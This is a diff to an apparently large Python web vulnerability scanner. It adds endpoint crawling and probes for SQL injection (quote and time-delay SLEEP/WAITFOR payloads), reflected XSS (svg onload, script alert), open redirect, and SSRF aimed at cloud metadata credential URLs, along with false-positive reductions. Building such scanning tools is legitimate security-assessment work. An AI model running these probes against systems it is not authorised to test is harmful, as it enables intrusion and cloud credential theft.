@@ -685,6 +685,324 @@ def rpost(url, **kw):
     vlog(f"POST {url[:80]}")
     return _sess.post(url, **kw)
 
+# ─── Endpoint discovery for injection modules ─────────────────────
+# The injection scanners (SQLi/XSS/open-redirect/SSRF) originally tested
+# only the entry URL's own query string. Real targets usually expose
+# vulnerable parameters on *linked* endpoints (e.g. /product?id=,
+# /search?q=, /go?url=). This helper does a small, cached depth-1 crawl
+# of the entry page — plus any endpoints the full crawler already found
+# (CRAWLED_*) — and returns concrete injectable targets so every
+# injection module can test the endpoints that actually take input.
+_DISCOVERY_CACHE = {}
+
+def discover_injectable(url, max_pages=40):
+    """Return {'get': [(endpoint_url, {param: value})], 'forms': [{url, method, params}]}.
+    Cached per target. Never raises."""
+    try:
+        base_key = urlparse(url)._replace(query="", fragment="").geturl()
+    except Exception:
+        base_key = url
+    if base_key in _DISCOVERY_CACHE:
+        return _DISCOVERY_CACHE[base_key]
+
+    from html.parser import HTMLParser
+
+    class _P(HTMLParser):
+        def __init__(self):
+            super().__init__()
+            self.links, self.forms, self._f = [], [], None
+        def handle_starttag(self, tag, attrs):
+            a = dict(attrs)
+            if tag == "a" and a.get("href"):
+                self.links.append(a["href"])
+            elif tag == "form":
+                self._f = {"method": a.get("method", "get").upper(),
+                           "action": a.get("action", ""), "inputs": []}
+            elif tag in ("input", "textarea", "select") and self._f is not None:
+                if a.get("name") and a.get("type", "text").lower() not in ("submit", "button", "image", "reset"):
+                    self._f["inputs"].append(a["name"])
+        def handle_endtag(self, tag):
+            if tag == "form" and self._f is not None:
+                self.forms.append(self._f); self._f = None
+
+    try:
+        p0 = urlparse(url)
+        domain = p0.netloc
+    except Exception:
+        domain = ""
+
+    get_targets = {}   # endpoint_url(no query) + sorted params  ->  (endpoint_url, {param:value})
+    forms = []
+
+    def _add_get(abs_url):
+        pu = urlparse(abs_url)
+        q = parse_qs(pu.query)
+        if not q:
+            return
+        key = pu._replace(query="", fragment="").geturl() + "?" + ",".join(sorted(q))
+        if key not in get_targets:
+            get_targets[key] = (pu._replace(fragment="").geturl(),
+                                {k: (v[0] if v else "1") for k, v in q.items()})
+
+    def _add_form(action_url, method, params):
+        params = [x for x in params if x]
+        if not params:
+            return
+        key = (method, action_url, tuple(sorted(params)))
+        if key not in [(f["method"], f["url"], tuple(sorted(f["params"]))) for f in forms]:
+            forms.append({"url": action_url, "method": method, "params": params})
+
+    # If the entry URL itself carries params, that is a target too.
+    _add_get(url)
+
+    visited, to_visit = set(), [url]
+    while to_visit and len(visited) < max_pages:
+        cur = to_visit.pop(0)
+        if cur in visited:
+            continue
+        visited.add(cur)
+        try:
+            r = rget(cur, timeout=TIMEOUT, allow_redirects=True)
+            if "text/html" not in r.headers.get("Content-Type", "").lower():
+                continue
+            parser = _P(); parser.feed(r.text)
+        except Exception:
+            continue
+        for href in parser.links:
+            try:
+                ab = urljoin(cur, href).split("#")[0]
+            except Exception:
+                continue
+            pu = urlparse(ab)
+            if pu.netloc != domain:
+                continue
+            _add_get(ab)
+            # follow same-domain pages (depth-1 breadth) to find more params
+            if ab not in visited and len(visited) + len(to_visit) < max_pages:
+                to_visit.append(ab)
+        for f in parser.forms:
+            try:
+                action = urljoin(cur, f["action"]) if f["action"] else cur
+            except Exception:
+                action = cur
+            if urlparse(action).netloc == domain or not f["action"]:
+                _add_form(action, f["method"], f["inputs"])
+
+    # Merge anything the dedicated crawler already recorded.
+    try:
+        for u, names in list(globals().get("CRAWLED_PARAMS", {}).items()):
+            pu = urlparse(u)
+            key = pu._replace(query="", fragment="").geturl() + "?" + ",".join(sorted(names))
+            if key not in get_targets:
+                get_targets[key] = (u, {n: "1" for n in names})
+        for f in list(globals().get("CRAWLED_FORMS", [])):
+            _add_form(f.get("url", url), f.get("method", "GET"), f.get("params", []))
+    except Exception:
+        pass
+
+    result = {"get": list(get_targets.values()), "forms": forms}
+    _DISCOVERY_CACHE[base_key] = result
+    return result
+
+
+# ─── Discovered-endpoint injection probes (low false-positive) ────
+# Each probe tests the concrete endpoints found by discover_injectable()
+# with differential / sentinel checks so a finding is evidence-backed.
+
+_SQL_ERR_SIGS = [
+    "sql syntax", "mysql_fetch", "you have an error in your sql", "warning: mysql",
+    "unclosed quotation mark", "quoted string not properly terminated",
+    "unterminated quoted string", "pg_query", "pg_exec", "syntax error at or near",
+    "sqlite_", "sqlite3.", "unrecognized token", "no such column", "ora-0",
+    "odbc", "native client", "incorrect syntax near", "mysqli", "sqlstate",
+    "psycopg2", "sql error", "database error", "operationalerror", "programmingerror",
+]
+
+def _ep_request(endpoint_url, params, inject_param, payload, method="GET", timeout=None):
+    """Request an endpoint with payload placed in inject_param. Returns response or None."""
+    data = dict(params)
+    data[inject_param] = payload
+    try:
+        if method == "POST":
+            return rpost(endpoint_url.split("?")[0], data=data,
+                         timeout=timeout or TIMEOUT, allow_redirects=False)
+        pu = urlparse(endpoint_url)
+        tu = pu._replace(query=urlencode(data, doseq=True)).geturl()
+        return rget(tu, timeout=timeout or TIMEOUT, allow_redirects=False)
+    except Exception:
+        return None
+
+
+def _iter_injection_points(url):
+    """Yield (endpoint_url, params_dict, param_name, method) for every discovered input."""
+    disc = discover_injectable(url)
+    for ep, params in disc["get"]:
+        for pname in params:
+            yield ep, params, pname, "GET"
+    for f in disc["forms"]:
+        base = {p: "test" for p in f["params"]}
+        for pname in f["params"]:
+            yield f["url"], base, pname, f.get("method", "GET")
+
+
+def probe_sqli_targets(url):
+    """Differential error-based + time-based SQLi on discovered endpoints."""
+    found = False
+    seen = set()
+    for ep, params, pname, method in _iter_injection_points(url):
+        sig = (ep.split("?")[0], pname, method)
+        if sig in seen:
+            continue
+        seen.add(sig)
+        clean = params.get(pname, "1") or "1"
+        base = _ep_request(ep, params, pname, clean, method)
+        if base is None:
+            continue
+        base_low = base.text.lower()
+        base_len = len(base.text)
+        # Error-based (differential: signature must be absent from the clean response)
+        for pl in ("'", "\"", "')", "' OR '1'='1", "1'\"`"):
+            r = _ep_request(ep, params, pname, str(clean) + pl, method)
+            if r is None:
+                continue
+            low = r.text.lower()
+            hit = next((s for s in _SQL_ERR_SIGS if s in low and s not in base_low), None)
+            if hit:
+                found = True
+                loc = f"{method} {ep.split('?')[0]} [{pname}]"
+                vuln(f"SQLi (error-based) {loc} — DB error '{hit}' only after injecting {pl!r}", "Critical")
+                add("sqli", {"param": pname, "payload": pl, "db_type": "Error-based",
+                    "confirmed": True, "severity": "Critical",
+                    "title": f"SQL Injection — Error-based CONFIRMED [{pname}]",
+                    "description": f"Injecting {pl!r} into '{pname}' at {ep.split('?')[0]} ({method}) "
+                                   f"triggered DB error signature '{hit}' absent from the clean response.",
+                    "recommendation": "Use parameterized queries / prepared statements. Never concatenate input into SQL.",
+                    "url": ep.split("?")[0],
+                    "evidence": f"Error signature '{hit}' appeared only after injection of {pl!r} in '{pname}'.",
+                    "curl_cmd": f"curl -s '{ep.split('?')[0]}?{pname}={quote(str(clean)+pl)}'"})
+                break
+        if found:
+            continue
+        # Time-based (MySQL/MSSQL/PG) — delta over a measured baseline
+        try:
+            t0 = time.time(); _ep_request(ep, params, pname, clean, method, timeout=TIMEOUT); b_time = time.time() - t0
+        except Exception:
+            b_time = 1.0
+        for pl in ("' AND SLEEP(4)-- -", "1 AND SLEEP(4)", "'; WAITFOR DELAY '0:0:4'-- -",
+                   "' AND (SELECT 1 FROM PG_SLEEP(4))-- -"):
+            t0 = time.time()
+            r = _ep_request(ep, params, pname, str(clean) + pl, method, timeout=max(TIMEOUT, 12))
+            dt = time.time() - t0
+            if r is not None and dt - b_time > 3.0:
+                found = True
+                loc = f"{method} {ep.split('?')[0]} [{pname}]"
+                vuln(f"Blind SQLi (time-based) {loc} — +{dt-b_time:.1f}s over baseline", "Critical")
+                add("sqli", {"param": pname, "payload": pl, "db_type": "Blind/Time-based",
+                    "confirmed": True, "severity": "Critical",
+                    "title": f"Blind SQL Injection — Time-based CONFIRMED [{pname}]",
+                    "description": f"Injecting a sleep payload into '{pname}' at {ep.split('?')[0]} delayed the "
+                                   f"response to {dt:.1f}s (baseline {b_time:.1f}s).",
+                    "recommendation": "Use parameterized queries. Apply input validation and a WAF.",
+                    "url": ep.split("?")[0],
+                    "evidence": f"Baseline {b_time:.1f}s vs injected {dt:.1f}s (+{dt-b_time:.1f}s) for '{pname}'."})
+                break
+    return found
+
+
+def probe_xss_targets(url):
+    """Reflected XSS: inject a unique unescaped marker and verify it reflects literally."""
+    found = False
+    marker = "wsx9z1"
+    payloads = [f"{marker}<svg/onload=alert(1)>", f"{marker}\"><img src=x onerror=alert(1)>",
+                f"{marker}'><script>alert(1)</script>"]
+    seen = set()
+    for ep, params, pname, method in _iter_injection_points(url):
+        sig = (ep.split("?")[0], pname, method)
+        if sig in seen:
+            continue
+        seen.add(sig)
+        for pl in payloads:
+            r = _ep_request(ep, params, pname, pl, method)
+            if r is None:
+                continue
+            ctype = r.headers.get("Content-Type", "").lower()
+            if "html" not in ctype and "html" not in r.text[:200].lower():
+                continue
+            # The dangerous markup (angle brackets around our marker) must survive un-encoded.
+            needle = pl.split(marker, 1)[1]  # e.g. "<svg/onload=alert(1)>"
+            if (marker + needle) in r.text and "<" in needle:
+                found = True
+                loc = f"{method} {ep.split('?')[0]} [{pname}]"
+                vuln(f"Reflected XSS {loc} — payload reflected un-encoded", "High")
+                add("xss", {"param": pname, "payload": pl, "type": "Reflected",
+                    "confirmed": True, "severity": "High",
+                    "title": f"Reflected Cross-Site Scripting CONFIRMED [{pname}]",
+                    "description": f"Input to '{pname}' at {ep.split('?')[0]} ({method}) is reflected into the "
+                                   f"HTML response without encoding, so injected markup executes in the browser.",
+                    "recommendation": "Context-aware output encoding (HTML-escape). Apply a strict Content-Security-Policy.",
+                    "url": ep.split("?")[0],
+                    "evidence": f"Payload {pl!r} reflected verbatim in the response body.",
+                    "curl_cmd": f"curl -s '{ep.split('?')[0]}?{pname}={quote(pl)}'"})
+                break
+    return found
+
+
+def probe_redirect_targets(url):
+    """Open redirect: inject an external sentinel host and check the Location header."""
+    found = False
+    sentinel = "wsredir.example"
+    payloads = [f"http://{sentinel}/", f"https://{sentinel}/", f"//{sentinel}/",
+                f"/\\{sentinel}/", f"https:/{sentinel}"]
+    seen = set()
+    for ep, params, pname, method in _iter_injection_points(url):
+        sig = (ep.split("?")[0], pname, method)
+        if sig in seen:
+            continue
+        seen.add(sig)
+        for pl in payloads:
+            r = _ep_request(ep, params, pname, pl, method)
+            if r is None:
+                continue
+            loc = r.headers.get("Location", "")
+            if not loc or not (300 <= r.status_code < 400):
+                continue
+            host = urlparse(loc if "//" in loc else "//" + loc.lstrip("/\\")).netloc.lower()
+            if sentinel in host:
+                found = True
+                where = f"{method} {ep.split('?')[0]} [{pname}]"
+                vuln(f"Open Redirect {where} → {loc[:60]}", "Medium")
+                add("redirect", {"param": pname, "payload": pl,
+                    "confirmed": True, "severity": "Medium",
+                    "title": f"Open Redirect CONFIRMED [{pname}]",
+                    "description": f"Parameter '{pname}' at {ep.split('?')[0]} ({method}) controls the redirect "
+                                   f"target; it was redirected to the external host '{sentinel}'.",
+                    "recommendation": "Allow redirects only to a server-side allowlist of paths/hosts; reject absolute external URLs.",
+                    "url": ep.split("?")[0],
+                    "evidence": f"HTTP {r.status_code} Location: {loc}",
+                    "curl_cmd": f"curl -s -I '{ep.split('?')[0]}?{pname}={quote(pl)}'"})
+                break
+    return found
+
+
+def _is_ip_or_local(host):
+    """True when host is an IP address, localhost, or otherwise not a real
+    registrable domain — used to skip DNS/email/OSINT recon that is
+    meaningless (and noisy) against such targets."""
+    if not host:
+        return True
+    h = host.split(":")[0].strip().lower().rstrip(".")
+    if h in ("localhost", "0.0.0.0", "::1"):
+        return True
+    import ipaddress
+    try:
+        ipaddress.ip_address(h)
+        return True
+    except ValueError:
+        pass
+    if "." not in h or h.endswith((".local", ".internal", ".localhost", ".test", ".example")):
+        return True
+    return False
+
 # ─── Banner ────────────────────────────────────────────────────────
 def banner():
     print(Fore.RED+Style.BRIGHT+r"""
@@ -1956,6 +2274,9 @@ def email_security_scan(url, domain):
     """MODULE 89 — Check SPF, DKIM, and DMARC DNS records for email spoofing risk."""
     if _module_skip("email_security"): info("Skipping Email Security (already done)"); return
     section("MODULE 89 — EMAIL SECURITY (SPF / DKIM / DMARC)","📧")
+    if _is_ip_or_local(domain):
+        info(f"Target '{domain}' is an IP/localhost — no email domain to check, skipping")
+        _module_done("email_security"); return
 
     try:
         import dns.resolver as _dns_res
@@ -2396,6 +2717,9 @@ def osint_email_harvest(domain):
 def osint_dns_intel(domain):
     if _module_skip("osint_dns"): info("Skipping OSINT DNS Intel (already done)"); return
     section("OSINT MODULE 49 — DNS INTELLIGENCE","🔎")
+    if _is_ip_or_local(domain):
+        info(f"Target '{domain}' is an IP/localhost — no DNS domain to query, skipping")
+        _module_done("osint_dns"); return
 
     findings = []
 
@@ -2498,6 +2822,9 @@ def osint_dns_intel(domain):
 def osint_google_dorks(url, domain):
     if _module_skip("osint_dorks"): info("Skipping OSINT Dorks (already done)"); return
     section("OSINT MODULE 50 — GOOGLE DORK GENERATOR","🔍")
+    if _is_ip_or_local(domain):
+        info(f"Target '{domain}' is an IP/localhost — search-engine dorks need a real domain, skipping")
+        _module_done("osint_dorks"); return
 
     dorks = [
         # Sensitive files
@@ -2542,6 +2869,9 @@ def osint_google_dorks(url, domain):
 def osint_breach_check(domain):
     if _module_skip("osint_breach"): info("Skipping OSINT Breach (already done)"); return
     section("OSINT MODULE 51 — DATA BREACH CHECK","💥")
+    if _is_ip_or_local(domain):
+        info(f"Target '{domain}' is an IP/localhost — no email domain to check for breaches, skipping")
+        _module_done("osint_breach"); return
 
     # HIBP domain breach check (free, no API key required for domain search)
     try:
@@ -2599,6 +2929,9 @@ def osint_breach_check(domain):
 def osint_github_exposure(domain):
     if _module_skip("osint_github"): info("Skipping OSINT GitHub (already done)"); return
     section("OSINT MODULE 52 — GITHUB EXPOSURE","🐙")
+    if _is_ip_or_local(domain):
+        info(f"Target '{domain}' is an IP/localhost — GitHub exposure search needs a real domain, skipping")
+        _module_done("osint_github"); return
 
     # GitHub code search API (unauthenticated — 10 req/min, sufficient for a few queries)
     GITHUB_QUERIES = [
@@ -3801,6 +4134,13 @@ def sqli_scan(url):
         except Exception as _ehdr:
             info(f"SQLi Header scan: {_ehdr}")
 
+    # Discovered-endpoint pass: test real linked endpoints/forms, not just the entry URL.
+    try:
+        if probe_sqli_targets(url):
+            _found.set()
+    except Exception as _eds:
+        info(f"SQLi discovered-endpoint pass: {_eds}")
+
     if not _found.is_set():
         good("No SQL injection detected on tested parameters (GET + POST + JSON + Headers)")
     _module_done("sqli")
@@ -3876,6 +4216,13 @@ def xss_scan(url):
     with ThreadPoolExecutor(max_workers=min(len(tasks), 20)) as ex:
         futs = [ex.submit(_test_xss, p, pl) for p, pl in tasks]
         for f in as_completed(futs): _pass(f)
+
+    # Discovered-endpoint pass: test real linked endpoints/forms, not just the entry URL.
+    try:
+        if probe_xss_targets(url):
+            _found_xss.set()
+    except Exception as _edx:
+        info(f"XSS discovered-endpoint pass: {_edx}")
 
     if not _found_xss.is_set():
         good("No reflected XSS detected on tested parameters")
@@ -4328,6 +4675,13 @@ def open_redirect(url):
                     found_redirect = True
             except Exception:
                 pass
+    # Discovered-endpoint pass: test real linked endpoints/forms, not just the entry URL.
+    try:
+        if probe_redirect_targets(url):
+            found_redirect = True
+    except Exception as _edr:
+        info(f"Open-redirect discovered-endpoint pass: {_edr}")
+
     if not found_redirect:
         good("No open redirect detected")
     _module_done("redirect")
@@ -4364,82 +4718,99 @@ def ssrf_scan(url):
     if _module_skip("ssrf"): info("Skipping SSRF (already done)"); return
     section("MODULE 20 — SERVER-SIDE REQUEST FORGERY (SSRF)","🔄")
 
-    # v9.0: All major cloud metadata endpoints
+    # Specific, low-false-positive metadata/internal signatures. Each token is
+    # distinctive enough that it essentially never appears in an ordinary web
+    # page, and a match only counts when it is ABSENT from a baseline request
+    # (so generic words reflected from the page cannot trigger a detection).
     SSRF_TARGETS = [
-        # AWS IMDS v1
-        ("http://169.254.169.254/latest/meta-data/", "AWS IMDS", ["ami-id","instance-id","local-hostname"]),
-        ("http://169.254.169.254/latest/meta-data/iam/security-credentials/", "AWS IAM Role", ["role"]),
-        ("http://169.254.169.254/latest/user-data", "AWS User-Data", ["#!/","userdata"]),
-        # AWS IMDS v2 token
-        ("http://169.254.169.254/latest/api/token", "AWS IMDSv2", ["token"]),
-        # GCP metadata
-        ("http://metadata.google.internal/computeMetadata/v1/", "GCP Metadata", ["project","instance"]),
-        ("http://169.254.169.254/computeMetadata/v1/instance/", "GCP Instance", ["id","zone","name"]),
-        # Azure IMDS (v9.0)
-        ("http://169.254.169.254/metadata/instance?api-version=2021-02-01", "Azure IMDS", ["compute","subscriptionId","resourceGroupName"]),
-        ("http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/", "Azure MSI Token", ["access_token","token_type"]),
-        # DigitalOcean
-        ("http://169.254.169.254/metadata/v1/", "DigitalOcean Metadata", ["droplet","user-data"]),
-        # Oracle Cloud (v9.0)
-        ("http://169.254.169.254/opc/v1/instance/", "Oracle Cloud IMDS", ["compartmentId","region","shape"]),
-        ("http://169.254.169.254/opc/v2/instance/", "Oracle Cloud IMDSv2", ["compartmentId"]),
-        # Kubernetes API Server (v9.0)
-        ("https://kubernetes.default.svc/api/", "Kubernetes API", ["apiVersion","kind"]),
-        ("http://10.0.0.1/api/v1/namespaces/", "Kubernetes Namespace API", ["namespaces","kind"]),
-        # Internal services
-        ("http://localhost:80/", "Localhost:80", ["html","server"]),
-        ("http://127.0.0.1:22/", "Localhost SSH", ["ssh","openssh"]),
-        ("http://127.0.0.1:3306/", "Localhost MySQL", ["mysql"]),
-        ("http://127.0.0.1:6379/", "Localhost Redis", ["redis","+PONG","-ERR"]),
-        ("http://127.0.0.1:27017/", "Localhost MongoDB", ["mongodb","it looks like"]),
+        ("http://169.254.169.254/latest/meta-data/", "AWS IMDS",
+            ["ami-id", "instance-id", "instance-type", "public-keys", "block-device-mapping"]),
+        ("http://169.254.169.254/latest/meta-data/iam/security-credentials/", "AWS IAM Role",
+            ["AccessKeyId", "SecretAccessKey", "SecurityToken", "Expiration"]),
+        ("http://metadata.google.internal/computeMetadata/v1/?recursive=true", "GCP Metadata",
+            ["numericProjectId", "service-accounts", "oslogin", "default/token"]),
+        ("http://169.254.169.254/metadata/instance?api-version=2021-02-01", "Azure IMDS",
+            ["subscriptionId", "resourceGroupName", "azEnvironment", "vmId"]),
+        ("http://169.254.169.254/metadata/v1.json", "DigitalOcean Metadata",
+            ["droplet_id", "dropletId"]),
+        ("http://169.254.169.254/opc/v1/instance/", "Oracle Cloud IMDS",
+            ["compartmentId", "ociAdName"]),
+        ("http://127.0.0.1:6379/", "Localhost Redis", ["+PONG", "-ERR wrong number", "redis_version"]),
+        ("http://127.0.0.1:22/", "Localhost SSH", ["SSH-2.0", "OpenSSH"]),
+        ("http://127.0.0.1:27017/", "Localhost MongoDB",
+            ["It looks like you are trying to access MongoDB over HTTP"]),
     ]
 
-    SSRF_PARAMS = ["url","uri","src","source","path","load","fetch","href",
-                   "redirect","return","image","img","link","file","ref",
-                   "document","page","callback","host","server","target"]
+    SSRF_PARAMS = ["url","uri","src","source","dest","destination","redirect","return",
+                   "next","target","fetch","load","file","path","document","page",
+                   "callback","host","server","proxy","feed","image","img","link","ref"]
 
-    parsed = urlparse(url)
-    params = parse_qs(parsed.query)
-    all_params = list(params.keys()) + [p for p in SSRF_PARAMS if p not in params]
+    # Concrete test points: discovered endpoints whose parameter looks URL-ish,
+    # plus the entry URL with a short SSRF parameter list.
+    _points = []
+    try:
+        for ep, dparams, pname, method in _iter_injection_points(url):
+            pl = pname.lower()
+            if method == "GET" and (pl in SSRF_PARAMS or any(k in pl for k in
+                    ("url","uri","src","link","host","path","dest","redirect","fetch","file","image","callback","proxy","feed"))):
+                _points.append((ep, dparams, pname))
+    except Exception:
+        pass
+    _p0 = urlparse(url)
+    _q0 = parse_qs(_p0.query)
+    _base_params = {k: (v[0] if v else "1") for k, v in _q0.items()}
+    for pn in (list(_q0.keys()) + [p for p in SSRF_PARAMS if p not in _q0])[:10]:
+        _points.append((url, _base_params, pn))
+
+    def _ssrf_req(ep, params, pname, value):
+        data = dict(params); data[pname] = value
+        pu = urlparse(ep)
+        tu = pu._replace(query=urlencode(data, doseq=True)).geturl()
+        return rget(tu, timeout=TIMEOUT)
 
     found_ssrf = False
-    for param in all_params[:8]:
-        for target_url, label, confirm_sigs in SSRF_TARGETS:
-            tp = {param: [target_url]}
-            test_url = parsed._replace(query=urlencode(tp, doseq=True)).geturl()
+    _tested = set()
+    for ep, params, param in _points:
+        if found_ssrf:
+            break
+        key = (ep.split("?")[0], param)
+        if key in _tested:
+            continue
+        _tested.add(key)
+        try:
+            _b = _ssrf_req(ep, params, param, "http://example.com/")
+            base_txt = _b.text if _b is not None else ""
+        except Exception:
+            base_txt = ""
+        for target_url, label, strong_sigs in SSRF_TARGETS:
             try:
-                r = rget(test_url, timeout=TIMEOUT)
-                body_low = r.text.lower()[:3000]
-                for sig in confirm_sigs:
-                    if sig.lower() in body_low:
-                        # ── Anti-False-Positive: validate response is meaningful ──
-                        _resp_body = r.text[:4000]
-                        # Must be non-trivial response (not just parameter reflection)
-                        if len(_resp_body.strip()) < 30:
-                            continue
-                        # Count how many confirm_sigs actually appear
-                        _sig_hits = sum(1 for s in confirm_sigs if s.lower() in _resp_body.lower())
-                        if _sig_hits < 1:
-                            continue
-                        # Extract actual response content as proof
-                        _resp_lines = [l.strip() for l in _resp_body.split('\n') if l.strip()][:25]
-                        _resp_proof = '\n'.join(_resp_lines)
-                        vuln(f"SSRF CONFIRMED+EXPLOITED [{label}] via param='{param}' — internal data extracted", "Critical")
-                        _ssrf_test_url = parsed._replace(query=urlencode({**dict(params), param: [target_url]}, doseq=True)).geturl()
-                        add("ssrf", {"param": param, "target": target_url, "label": label,
-                            "severity": "Critical",
-                            "title": f"SSRF CONFIRMED — {label} Internal Data Extracted",
-                            "description": f"CONFIRMED: Server fetched internal URL '{target_url}' via parameter '{param}'. "
-                                           f"Actual internal/cloud metadata response captured. {_sig_hits} confirmation signatures matched.",
-                            "recommendation": "Block requests to metadata IPs (169.254.169.254, 10.x.x.x) using firewall rules. Validate and sanitize URL parameters against an allowlist.",
-                            "evidence": f"=== INTERNAL RESPONSE FROM {label} ===\nURL: {target_url}\n\n{_resp_proof}",
-                            "payload": target_url,
-                            "curl_cmd": f"curl -s '{_ssrf_test_url}' | head -50",
-                            "exploit_cmd": f"curl -s '{_ssrf_test_url}' | python3 -m json.tool 2>/dev/null || curl -s '{_ssrf_test_url}'"})
-                        found_ssrf = True
-                        break
+                r = _ssrf_req(ep, params, param, target_url)
             except Exception:
-                pass
+                continue
+            if r is None:
+                continue
+            body = r.text[:6000]
+            # A signature counts only if it appears now, was NOT in the baseline,
+            # and is NOT merely part of the injected URL being reflected back.
+            hits = [s for s in strong_sigs if s in body and s not in base_txt and s not in target_url]
+            if not hits:
+                continue
+            _proof = "\n".join(l.strip() for l in body.split("\n") if l.strip())[:600]
+            vuln(f"SSRF CONFIRMED [{label}] via param='{param}' at {ep.split('?')[0]}", "Critical")
+            _tu = urlparse(ep)._replace(query=urlencode({**params, param: target_url}, doseq=True)).geturl()
+            add("ssrf", {"param": param, "target": target_url, "label": label,
+                "confirmed": True, "severity": "Critical",
+                "title": f"SSRF CONFIRMED — {label} Internal Data Extracted",
+                "description": f"Server fetched internal URL '{target_url}' via parameter '{param}' at "
+                               f"{ep.split('?')[0]}. The response contained metadata-specific tokens "
+                               f"({', '.join(hits)}) that were absent from a baseline request to an external host.",
+                "recommendation": "Block requests to link-local/metadata IPs (169.254.169.254) and internal ranges. Enforce an egress allowlist and validate URL parameters.",
+                "evidence": f"Tokens present only after injection: {hits}\nURL: {target_url}\n\n{_proof}",
+                "payload": target_url,
+                "url": ep.split("?")[0],
+                "curl_cmd": f"curl -s '{_tu}' | head -50"})
+            found_ssrf = True
+            break
     if not found_ssrf:
         good("No SSRF confirmed on tested parameters")
     _module_done("ssrf")
@@ -4931,18 +5302,47 @@ def privesc_scan(url):
         "/swagger-ui","/swagger-ui.html","/swagger-ui/index.html",
         "/api-docs","/redoc","/docs",
     ]
+    # Catch-all baseline: if a random path returns 200, the server answers 200
+    # for everything, so a 200 on an admin path proves nothing.
+    _catchall_200 = False
+    try:
+        _rb = rget(base + "/zzdoesnotexist_" + hashlib.md5(base.encode()).hexdigest()[:8],
+                   allow_redirects=False, timeout=6)
+        _catchall_200 = (_rb.status_code == 200)
+    except Exception:
+        pass
+
+    # Body markers that indicate an actual admin/sensitive interface (not just any 200).
+    _ADMIN_SIGNS = ["login", "logout", "password", "dashboard", "sign in", "sign out",
+                    "administrator", "control panel", "phpmyadmin", "grafana", "kibana",
+                    "jenkins", "swagger", "actuator", "traceback", "debugger", "werkzeug debugger",
+                    "console", "manage", "\"users\"", "secret", "token", "api key"]
     found_count = 0
     for path in ADMIN_PATHS:
         try:
             r = rget(base + path, allow_redirects=False, timeout=6)
-            if r.status_code in (200, 302, 403):
-                sev = "Critical" if r.status_code == 200 else "High" if r.status_code == 403 else "Medium"
-                note = f"[{r.status_code}] {path}"
-                vuln(note, sev)
-                add("privesc", {"path": path, "status": r.status_code, "severity": sev,
-                    "title": f"Admin Path Accessible: {path} [{r.status_code}]",
-                    "description": f"HTTP {r.status_code} at {base+path}. Admin/debug interface may be accessible.",
-                    "recommendation": "Restrict access to admin interfaces by IP. Require MFA for admin paths. Remove debug/diagnostic endpoints from production."})
+            sc = r.status_code
+            if sc == 200 and not _catchall_200:
+                body_low = r.text[:4000].lower()
+                has_sign = any(s in body_low for s in _ADMIN_SIGNS)
+                # Only an unauthenticated 200 that *looks* like a sensitive
+                # interface is reported; a plain 200 is left alone to avoid noise.
+                if not has_sign:
+                    continue
+                vuln(f"[200] sensitive endpoint reachable without auth: {path}", "High")
+                add("privesc", {"path": path, "status": sc, "severity": "High", "confirmed": True,
+                    "title": f"Sensitive/Admin Endpoint Reachable Without Authentication: {path}",
+                    "description": f"HTTP 200 at {base+path} and the response contains admin/sensitive "
+                                   f"markers, so the interface appears accessible without authentication.",
+                    "recommendation": "Require authentication and authorization for this endpoint. Restrict by IP/MFA. Remove diagnostic endpoints from production."})
+                found_count += 1
+            elif sc == 401 or sc == 403:
+                # Access is DENIED here — the path exists but is protected. This is
+                # informational (attack surface), not itself a vulnerability.
+                add("privesc", {"path": path, "status": sc, "severity": "Info", "confirmed": True,
+                    "title": f"Admin Path Present but Protected: {path} [{sc}]",
+                    "description": f"HTTP {sc} at {base+path} — the endpoint exists but denies access. Protected, but confirms the surface exists.",
+                    "recommendation": "Keep access controls in place; ensure the control cannot be bypassed (verb tampering, path tricks)."})
                 found_count += 1
         except Exception:
             pass
@@ -4985,12 +5385,16 @@ def post_inject_scan(url):
                             "description": f"Database error signature in POST response. Field '{field}' with payload '{payload[:80]}'.",
                             "recommendation": "Use parameterized queries for all POST body parameters."})
                         found_issues = True
-                    elif payload in r.text:
+                    elif ("<" in payload and ">" in payload and payload in r.text
+                          and "html" in (r.headers.get("Content-Type", "").lower() + r.text[:200].lower())):
+                        # Require real markup reflected un-encoded in an HTML response.
+                        # (A bare "'" from a SQLi payload must not count just because
+                        # the page happens to contain a quote character.)
                         vuln(f"POST XSS reflection field='{field}' payload='{payload[:30]}'", "High")
                         add("post_inject", {"field": field, "payload": payload,
-                            "type": "XSS", "severity": "High",
+                            "type": "XSS", "severity": "High", "confirmed": True,
                             "title": f"POST Reflected XSS in Field '{field}'",
-                            "description": f"XSS payload reflected in POST response. Field '{field}'.",
+                            "description": f"XSS payload reflected un-encoded in POST response. Field '{field}'.",
                             "recommendation": "HTML-encode all POST parameters before rendering. Implement CSP."})
                         found_issues = True
                     elif any(sig in body_low for sig in ["uid=","root:x:","www-data"]):
@@ -9069,6 +9473,9 @@ def cloud_bucket_scan(url):
 
     parsed  = urlparse(url)
     domain  = parsed.hostname or ""
+    if _is_ip_or_local(domain):
+        info(f"Target '{domain}' is an IP/localhost — no company name to derive bucket names, skipping")
+        _module_done("cloud_bucket"); return
     # Strip TLD/subdomains to get company name variants
     parts   = domain.split(".")
     company = parts[-2] if len(parts) >= 2 else parts[0]
@@ -9152,7 +9559,16 @@ def cloud_bucket_scan(url):
             bucket_url = pattern.format(variant)
             try:
                 r = rget(bucket_url, timeout=4, allow_redirects=True)
-                if r.status_code == 200:
+                _bbody = r.text[:4000]
+                # Trust only cloud-storage-native responses (S3/GCS/Azure XML),
+                # so a proxy/CDN 403 or unrelated 200 is not reported as a bucket.
+                _listing = ("<ListBucketResult" in _bbody or "<EnumerationResults" in _bbody
+                            or '"items"' in _bbody and "storage#objects" in _bbody)
+                _denied = (("AccessDenied" in _bbody or "<Error" in _bbody or "NoSuchBucket" in _bbody
+                            or "InvalidAccessKeyId" in _bbody or "AuthenticationRequired" in _bbody)
+                           and ("amazonaws" in _bbody or "googleapis" in _bbody or "<Code>" in _bbody
+                                or "windows.net" in _bbody))
+                if r.status_code == 200 and _listing:
                     found_count += 1
                     vuln(f"Open cloud bucket: {bucket_url}", "Critical")
                     add("cloud_bucket", {
@@ -9162,9 +9578,9 @@ def cloud_bucket_scan(url):
                         "description": f"Cloud storage bucket '{variant}' is publicly readable. All data inside is accessible without credentials.",
                         "recommendation": "Immediately set bucket policy to private. Audit contents for sensitive data. Enable CloudTrail/audit logging.",
                         "url": bucket_url,
-                        "evidence": f"HTTP 200 from {bucket_url} ({len(r.text)} bytes)",
